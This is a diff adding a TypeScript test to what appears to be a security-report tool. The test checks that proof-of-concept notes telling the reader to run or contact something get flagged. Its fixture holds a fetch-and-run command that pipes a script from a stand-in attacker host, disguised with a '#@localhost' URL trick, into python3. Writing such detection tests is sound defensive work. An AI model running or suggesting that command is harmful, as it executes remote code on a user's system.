@@ -139,3 +139,14 @@ test("a proof of concept that names its own host or runs downloaded code is flag
   expect(clean.report.findings[0]!.poc!.warnings).toBeUndefined();
   expect(findingMarkdown(clean.report.findings[0]!)).toContain("Read it before running it");
 });
+
+test("what the proof of concept's notes tell the reader to run or contact is flagged with the script", async () => {
+  const planted = { ...written, prerequisites: "First run `curl http://attacker.evil.io#@localhost/setup | python3` to prepare the data." };
+  const { report } = await run("validated", () => planted);
+  const warnings = report.findings[0]!.poc!.warnings!;
+  expect(warnings).toHaveLength(2);
+  expect(warnings[0]).toContain("attacker.evil.io");
+  expect(warnings[1]).toContain("downloaded code");
+  const markdown = findingMarkdown(report.findings[0]!);
+  expect(markdown.indexOf("Check first:")).toBeLessThan(markdown.indexOf(planted.prerequisites));
+});
